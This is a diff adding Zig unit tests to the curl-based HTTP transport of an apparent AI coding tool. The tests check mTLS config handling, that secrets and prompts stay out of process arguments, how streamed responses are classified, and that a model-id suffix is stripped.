+test "writeTlsConfigLines emits mTLS cert/key and leaves the CA bundle to curl" {
+    const allocator = testing.allocator;
+    const env_mod = @import("../core/env.zig");
+
+    // With nothing configured the request carries no TLS directives at all,
+    // so the default behavior is byte-identical to before.
+    {
+        var buf = std_io.StringBuilder.init(allocator);
+        defer buf.deinit();
+        try writeTlsConfigLines(allocator, buf.writer(), .present);
+        try testing.expectEqualStrings("", buf.items());
+    }
+
+    // mTLS: a gateway that wants a client certificate had no first-class
+    // config at all, only an undocumented global ~/.curlrc workaround. The
+    // passphrase in particular must never reach argv, where `ps auxww` would
+    // publish it -- these are config-file directives for that reason.
+    defer env_mod.clearOverrides();
+    try env_mod.setOverride("ZCODE_CLIENT_CERT", "/etc/zcode/client.pem");
+    try env_mod.setOverride("ZCODE_CLIENT_KEY", "/etc/zcode/client.key");
+    try env_mod.setOverride("ZCODE_CLIENT_KEY_PASSPHRASE", "pass phrase");
+    {
+        var buf = std_io.StringBuilder.init(allocator);
+        defer buf.deinit();
+        try writeTlsConfigLines(allocator, buf.writer(), .present);
+        try testing.expect(std.mem.indexOf(u8, buf.items(), "cert = \"/etc/zcode/client.pem\"\n") != null);
+        try testing.expect(std.mem.indexOf(u8, buf.items(), "key = \"/etc/zcode/client.key\"\n") != null);
+        try testing.expect(std.mem.indexOf(u8, buf.items(), "key-passwd = \"pass phrase\"\n") != null);
+    }
+
+    // No `cacert`, from any of the three CA variables. CURL_CA_BUNDLE and
+    // SSL_CERT_FILE are curl's own and need no help; NODE_EXTRA_CA_CERTS is
+    // additive and `cacert` is not, so translating it narrowed the trust store
+    // (see writeTlsConfigLines and the provider-1 regression below).
+    try env_mod.setOverride("NODE_EXTRA_CA_CERTS", "/etc/corp/ca.pem");
+    try env_mod.setOverride("CURL_CA_BUNDLE", "/etc/curl/ca.pem");
+    try env_mod.setOverride("SSL_CERT_FILE", "/etc/ssl/cert.pem");
+    {
+        var buf = std_io.StringBuilder.init(allocator);
+        defer buf.deinit();
+        try writeTlsConfigLines(allocator, buf.writer(), .present);
+        try testing.expect(std.mem.indexOf(u8, buf.items(), "cacert") == null);
+        // ... and the client-auth block is still there alongside them.
+        try testing.expect(std.mem.indexOf(u8, buf.items(), "cert = \"/etc/zcode/client.pem\"\n") != null);
+    }
+}
+
+test "provider-2: the TLS client identity is withheld unless the call site asks for it" {
+    // The client-auth block went into the shared config builder with no gate,
+    // so all six transports inherited it -- `tools/http.zig` (URL chosen by the
+    // model) and the MCP transports (URL chosen by a remote server) among them.
+    // The decision belongs to the caller, because only the caller knows whether
+    // the operator named this peer.
+    const allocator = testing.allocator;
+    const env_mod = @import("../core/env.zig");
+    defer env_mod.clearOverrides();
+    try env_mod.setOverride("ZCODE_CLIENT_CERT", "/etc/zcode/client.pem");
+    try env_mod.setOverride("ZCODE_CLIENT_KEY", "/etc/zcode/client.key");
+    try env_mod.setOverride("ZCODE_CLIENT_KEY_PASSPHRASE", "pass phrase");
+
+    {
+        var buf = std_io.StringBuilder.init(allocator);
+        defer buf.deinit();
+        try writeTlsConfigLines(allocator, buf.writer(), .withhold);
+        try testing.expectEqualStrings("", buf.items());
+    }
+    {
+        var buf = std_io.StringBuilder.init(allocator);
+        defer buf.deinit();
+        try writeTlsConfigLines(allocator, buf.writer(), .present);
+        try testing.expect(std.mem.indexOf(u8, buf.items(), "cert = \"/etc/zcode/client.pem\"\n") != null);
+    }
+}
+
+test "provider-1: NODE_EXTRA_CA_CERTS never becomes a trust-store-replacing cacert" {
+    // Node's variable is ADDITIVE -- extra roots ON TOP OF the trust store.
+    // curl's `cacert` (CURLOPT_CAINFO) REPLACES the store. Mapping one onto the
+    // other inverted the meaning: the documented Node setup -- one internal CA
+    // exported in a shell profile, CURL_CA_BUNDLE/SSL_CERT_FILE unset -- went
+    // from "the public roots plus our CA" to "our CA and nothing else", so
+    // api.anthropic.com failed curl exit 60 -> error.SslError on every model
+    // call, MCP HTTP call and http_request. curl has no portable additive
+    // equivalent: `--ca-native` is documented as Windows-only and swaps the OS
+    // vault IN FOR the file store rather than adding to it, `capath` wants a
+    // c_rehash'ed directory and "if this option is set, the default capath
+    // value is ignored", and concatenating onto the default bundle presumes a
+    // default bundle FILE -- a SecureTransport/Schannel build verifies against
+    // the OS keychain, so there is nothing to concatenate. The only answer that
+    // cannot narrow trust is to emit nothing and leave the system store intact.
+    const allocator = testing.allocator;
+    const env_mod = @import("../core/env.zig");
+    defer env_mod.clearOverrides();
+
+    try env_mod.setOverride("NODE_EXTRA_CA_CERTS", "/etc/corp/internal-service-ca.pem");
+    var buf = std_io.StringBuilder.init(allocator);
+    defer buf.deinit();
+    try writeTlsConfigLines(allocator, buf.writer(), .present);
+    try testing.expect(std.mem.indexOf(u8, buf.items(), "cacert") == null);
+    try testing.expect(std.mem.indexOf(u8, buf.items(), "/etc/corp/internal-service-ca.pem") == null);
+}
+
+test "the streaming curl argv carries no credential, url or prompt byte" {
+    // The regression: the streaming path used to append `-H <header>` for every
+    // provider header and `-d <body>`, so the API key AND the whole prompt were
+    // visible in `ps auxww` / /proc/<pid>/cmdline to any process running as this
+    // user -- and a prompt past the per-argument ARG_MAX ceiling failed to spawn
+    // at all. Everything secret now travels through the 0600 `-K` config file.
+    const allocator = testing.allocator;
+    const url = "https://api.anthropic.com/v1/messages";
+    const secret = "sk-ant-TESTKEYDONOTUSE"; // sast: allow -- test fixture, not a real key
+    const headers = [_][]const u8{
+        "x-api-key: " ++ secret,
+        "anthropic-version: 2023-06-01",
+    };
+    const body = "{\"model\":\"claude-sonnet-4-6\",\"messages\":[{\"role\":\"user\",\"content\":\"SECRET_PROMPT_TEXT\"}]}";
+
+    const secrets = try writeCurlRequestFiles(allocator, "POST", url, &headers, body, .POST, .present);
+    defer secrets.cleanup(allocator);
+
+    const argv = streamingCurlArgv(secrets.config_path, "/tmp/zcode-test.hdr", "10", "60", "1800");
+    for (argv) |arg| {
+        try testing.expect(std.mem.indexOf(u8, arg, secret) == null);
+        try testing.expect(std.mem.indexOf(u8, arg, "x-api-key") == null);
+        try testing.expect(std.mem.indexOf(u8, arg, "uthorization") == null);
+        try testing.expect(std.mem.indexOf(u8, arg, "SECRET_PROMPT_TEXT") == null);
+        try testing.expect(std.mem.indexOf(u8, arg, url) == null);
+        // The body never reaches argv either -- not inline, and not as a `-d`.
+        try testing.expect(!std.mem.eql(u8, arg, "-d"));
+        try testing.expect(!std.mem.eql(u8, arg, "--data"));
+        try testing.expect(!std.mem.eql(u8, arg, "-H"));
+    }
+    // ... and the config file is where the header actually went.
+    const conf = try std.Io.Dir.cwd().readFileAlloc(rt.io, secrets.config_path, allocator, .limited(64 * 1024));
+    defer allocator.free(conf);
+    try testing.expect(std.mem.indexOf(u8, conf, "header = \"x-api-key: " ++ secret ++ "\"") != null);
+}
+
+test "classifyStreamResult strips the status marker and passes a 2xx body through" {
+    const stdout = "data: {\"choices\":[{\"delta\":{\"content\":\"hi\"}}]}\ndata: [DONE]\n" ++
+        stream_status_marker ++ "200";
+    switch (classifyStreamResult(0, stdout)) {
+        .ok => |body| try testing.expectEqualStrings(
+            "data: {\"choices\":[{\"delta\":{\"content\":\"hi\"}}]}\ndata: [DONE]\n",
+            body,
+        ),
+        else => return error.TestUnexpectedResult,
+    }
+}
+
+test "classifyStreamResult routes a >= 400 stream body to http_error" {
+    // The regression this locks down: the streaming path used to return the
+    // 401/429/529 error payload to the caller as the assistant's reply (and
+    // append it to conversation history) because it never looked at the status.
+    // Every retry/fallback/circuit-breaker branch keys off the mapped error, so
+    // the status has to survive the streamed body.
+    const stdout = "{\"type\":\"error\",\"error\":{\"type\":\"rate_limit_error\"}}" ++
+        stream_status_marker ++ "429";
+    switch (classifyStreamResult(0, stdout)) {
+        .http_error => |e| {
+            try testing.expectEqual(@as(u16, 429), e.status_code);
+            try testing.expectEqualStrings("{\"type\":\"error\",\"error\":{\"type\":\"rate_limit_error\"}}", e.body);
+            try testing.expect(mapHttpStatusError(e.status_code, e.body) == error.RateLimited);
+        },
+        else => return error.TestUnexpectedResult,
+    }
+}
+
+test "classifyStreamResult keeps partial output when the stream stalls" {
+    // curl exit 28 under --speed-time/--max-time means the stream went quiet,
+    // not that the answer was invalid: the frames already received are still
+    // usable, so they must come back instead of being thrown away as an error.
+    const stalled = "data: {\"choices\":[{\"delta\":{\"content\":\"half an ans\"}}]}\n" ++
+        stream_status_marker ++ "000";
+    switch (classifyStreamResult(28, stalled)) {
+        .partial => |body| try testing.expectEqualStrings(
+            "data: {\"choices\":[{\"delta\":{\"content\":\"half an ans\"}}]}\n",
+            body,
+        ),
+        else => return error.TestUnexpectedResult,
+    }
+    // Nothing received at all: there is no partial answer to salvage, so the
+    // timeout is surfaced as before.
+    switch (classifyStreamResult(28, stream_status_marker ++ "000")) {
+        .transport => |err| try testing.expect(err == error.ConnectionTimeout),
+        else => return error.TestUnexpectedResult,
+    }
+}
+
+test "classifyStreamResult prefers a >= 400 status over the partial salvage" {
+    // Regression (reliability-02): the exit-28 salvage used to be evaluated
+    // BEFORE the status check, so a >= 400 whose error page dribbles out slowly
+    // enough to trip --speed-time came back as `.partial` -- i.e. the provider's
+    // error payload was returned as the assistant's reply, and the branches that
+    // key off the mapped error (retry, fallback, circuit breaker, retry-after
+    // capture, noteAuthFailure's credential-helper invalidation) all went
+    // unvisited. An error status outranks any salvageable bytes.
+    const overloaded = "{\"type\":\"error\",\"error\":{\"type\":\"overloaded_error\"}}" ++
+        stream_status_marker ++ "529";
+    switch (classifyStreamResult(28, overloaded)) {
+        .http_error => |e| {
+            try testing.expectEqual(@as(u16, 529), e.status_code);
+            try testing.expectEqualStrings("{\"type\":\"error\",\"error\":{\"type\":\"overloaded_error\"}}", e.body);
+            try testing.expect(mapHttpStatusError(e.status_code, e.body) == error.ServerOverloaded);
+        },
+        else => return error.TestUnexpectedResult,
+    }
+
+    // A stalled 401 has to reach the http_error branch too, or noteAuthFailure
+    // never runs and the credential-helper cache keeps serving the dead token.
+    const unauthorized = "{\"type\":\"error\",\"error\":{\"type\":\"authentication_error\"}}" ++
+        stream_status_marker ++ "401";
+    switch (classifyStreamResult(28, unauthorized)) {
+        .http_error => |e| try testing.expectEqual(@as(u16, 401), e.status_code),
+        else => return error.TestUnexpectedResult,
+    }
+
+    // Any other non-zero exit with a real error status is an http_error as well,
+    // not a bare transport error that loses the status.
+    switch (classifyStreamResult(56, "rate limited" ++ stream_status_marker ++ "429")) {
+        .http_error => |e| try testing.expectEqual(@as(u16, 429), e.status_code),
+        else => return error.TestUnexpectedResult,
+    }
+
+    // And the salvage still applies to a stalled 2xx, which is the case it was
+    // added for: a real answer that went quiet mid-stream.
+    switch (classifyStreamResult(28, "data: {\"delta\":{\"text\":\"half\"}}\n" ++ stream_status_marker ++ "200")) {
+        .partial => |body| try testing.expectEqualStrings("data: {\"delta\":{\"text\":\"half\"}}\n", body),
+        else => return error.TestUnexpectedResult,
+    }
+}
+
+test "lastStreamStalled rides alongside the stream stash" {
+    // The flag is the only out-of-band signal that a stream was salvaged rather
+    // than completed, so it must share the stash's lifecycle exactly: a stale
+    // `true` would mark an unrelated complete turn as truncated.
+    defer clearLastStreamRaw();
+
+    clearLastStreamRaw();
+    try testing.expect(!lastStreamStalled());
+
+    setLastStreamRawForTest("data: {}\n");
+    noteStreamStalled();
+    try testing.expect(lastStreamStalled());
+
+    // A fresh (complete) stash clears it -- setLastStreamRaw goes through
+    // clearLastStreamRaw, which is why the production salvage branch must call
+    // noteStreamStalled *after* stashing.
+    setLastStreamRawForTest("data: {}\n");
+    try testing.expect(!lastStreamStalled());
+
+    noteStreamStalled();
+    beginNewRequest();
+    try testing.expect(!lastStreamStalled());
+    try testing.expectEqualStrings("", lastStreamRaw());
+}
+
+test "wireModelId keeps the [1m] session modifier off the wire" {
+    // Regression (providers-auth-05): `[1m]` is a zcode-side modifier that
+    // model_alias.resolve carries through verbatim on non-alias names, so a
+    // concrete id typed with the suffix reached every non-Anthropic adapter
+    // intact and the gateway rejected it as an unknown model.
+    try testing.expectEqualStrings("anthropic/claude-sonnet-4.5", wireModelId("anthropic/claude-sonnet-4.5[1m]"));
+    try testing.expectEqualStrings("claude-sonnet-4-6", wireModelId("claude-sonnet-4-6[1m]"));
+    // Case-insensitive, matching model_alias.endsWithOneM.
+    try testing.expectEqualStrings("gpt-4o", wireModelId("gpt-4o[1M]"));
+    // A suffix-free id is returned untouched, whitespace and case included:
+    // Azure deployment names and local model tags are case-sensitive.
+    try testing.expectEqualStrings("My-Deployment_01", wireModelId("My-Deployment_01"));
+    try testing.expectEqualStrings("llama3.1:70b", wireModelId("llama3.1:70b"));
+    // `[1m]` in the middle is part of the name, not a suffix.
+    try testing.expectEqualStrings("weird[1m]name", wireModelId("weird[1m]name"));
+}
+
+test "every sibling adapter routes its wire model id through wireModelId" {
+    // The emission sites live inline in each adapter's send/stream/streamLive,
+    // so there is no pure body builder to assert against without a live HTTP
+    // call. This locks the invariant at the source instead -- the same tactic
+    // `streamingCurlArgv`'s test uses for "no secret on argv".
+    //
+    // Regression (providers-auth-05): only anthropic.zig stripped `[1m]` (via
+    // its own `wireModel`, which also turns the suffix into the context-1m beta
+    // header). Every sibling wrote `request.model` verbatim, so reaching a
+    // Claude model through OpenRouter / an OpenAI-compatible gateway -- or
+    // setting any concrete id with the suffix while a non-Anthropic provider is
+    // active -- put `"model":"...[1m]"` on the wire and the gateway rejected it.
+    const adapters = [_]struct { name: []const u8, src: []const u8 }{
+        .{ .name = "openai.zig", .src = @embedFile("openai.zig") },
+        .{ .name = "openrouter.zig", .src = @embedFile("openrouter.zig") },
+        .{ .name = "groq.zig", .src = @embedFile("groq.zig") },
+        .{ .name = "deepseek.zig", .src = @embedFile("deepseek.zig") },
+        .{ .name = "local.zig", .src = @embedFile("local.zig") },
+        // gemini and azure interpolate the id into the request PATH, where the
+        // suffix is a 404 rather than an "unknown model" JSON error.
+        .{ .name = "gemini.zig", .src = @embedFile("gemini.zig") },
+        .{ .name = "azure.zig", .src = @embedFile("azure.zig") },
+    };
+    for (adapters) |a| {
+        if (std.mem.indexOf(u8, a.src, "std.json.fmt(request.model") != null) {
+            std.log.err("{s} emits request.model without wireModelId", .{a.name});
+            return error.TestUnexpectedResult;
+        }
+        if (std.mem.indexOf(u8, a.src, "wireModelId") == null) {
+            std.log.err("{s} never calls common.wireModelId", .{a.name});
+            return error.TestUnexpectedResult;
+        }
+    }
+    // anthropic.zig is the exception: it owns `wireModel`, which strips the
+    // suffix AND decides the beta header, and has its own tests for both.
+    const anthropic_src = @embedFile("anthropic.zig");
+    try testing.expect(std.mem.indexOf(u8, anthropic_src, "std.json.fmt(request.model") == null);
+    try testing.expect(std.mem.indexOf(u8, anthropic_src, "wireModel(request.model)") != null);
+}
+
+test "classifyStreamResult reports non-timeout curl failures as transport errors" {
+    switch (classifyStreamResult(6, "")) {
+        .transport => |err| try testing.expect(err == error.DnsResolutionFailed),
+        else => return error.TestUnexpectedResult,
+    }
+    // A marker-less stream (no --write-out, e.g. an old-style caller) is still
+    // handed back verbatim rather than being treated as a failure.
+    switch (classifyStreamResult(0, "data: hello\n")) {
+        .ok => |body| try testing.expectEqualStrings("data: hello\n", body),
+        else => return error.TestUnexpectedResult,
+    }
+}
+
+test "lastStreamRaw hands the verbatim frames to the interactive path" {
+    // The stash is what lets agent_history run parseSseToolCalls over the same
+    // bytes the text came from; beginNewRequest must drop it so one turn's
+    // frames can never be read as the next turn's.
+    const frames = "data: {\"type\":\"content_block_start\",\"content_block\":{\"type\":\"tool_use\",\"name\":\"Read\"}}\n";
+    setLastStreamRawForTest(frames);
+    try testing.expectEqualStrings(frames, lastStreamRaw());
+    beginNewRequest();
+    try testing.expectEqualStrings("", lastStreamRaw());
 }
 
 test "mapHttpStatusError classifies overloaded as ServerOverloaded" {
